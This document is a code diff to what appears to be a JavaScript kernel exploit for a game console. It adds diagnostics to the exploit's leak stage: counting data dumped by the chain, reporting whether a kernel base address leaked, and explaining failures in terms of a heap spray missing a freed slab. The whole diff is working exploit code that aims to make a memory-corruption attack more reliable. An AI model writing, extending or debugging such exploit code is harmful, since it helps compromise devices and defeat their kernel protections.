@@ -2157,6 +2157,23 @@ async function attempt(ctx, opts) {
           + " -- stopping here");
       return false;
     }
+    /* ---- nz/head diagnostic: how much data did the chain dump? ---------- */
+    let leakNz = 0, leakHead = [];
+    for (let lo = 0; lo <= TUNE.window - 8; lo += 8) {
+      const aa = at(lo);
+      if (aa.low !== 0 || aa.hi !== 0) {
+        leakNz++;
+        if (leakHead.length < 8) leakHead.push("+" + lo.toString(16) + ":" + text(aa));
+      }
+    }
+    STATE.leak = {
+      anchor: "0x" + K.anchor.toString(16),
+      found: found ? text(found) : null,
+      voted: voted ? text(voted) : null,
+      nz: leakNz,
+      head: leakHead.join(" ") || "(empty)",
+    };
+
     found = found || voted;
     if (found && ((found.low - K.anchor) >>> 0) % 0x4000 !== 0) {
       const rem = ((found.low - K.anchor) >>> 0) % 0x4000;
@@ -2169,12 +2186,19 @@ async function attempt(ctx, opts) {
     say("[1] leak: queue=" + r + " sprays=" + shot.sprayed + " anchor="
         + (found ? text(found) : "missed")
         + ((found && voted && same(found, voted)) ? " (both readings agree)" : ""));
+    say("[1] diag: nz=" + leakNz + " head=" + (leakHead.join(" ") || "(empty)"));
+    if (leakNz === 0) say("[1] WINDOW IS EMPTY -- chain never wrote to the buffer");
+    say("DIAG KERNEL BASE: " + (found ? "OK " + text(found) : "FAIL no base leak"));
     if (shot.why) say("  why: " + shot.why);
     if (!found) {
       if (r === null && shot.sprayed === 0) {
         say("    pipe/dup failed -- this boot may be spent, reboot the console.");
+      } else if (leakNz === 0) {
+        say("    chain did not execute -- spray missed the freed slab entirely");
+        STATE.retry = true;
       } else {
-        say("    the spray did not take");
+        say("    chain ran (" + leakNz + " qwords) but anchor pattern not found");
+        say("    head: " + leakHead.join(" "));
         STATE.retry = true;
       }
       return false;
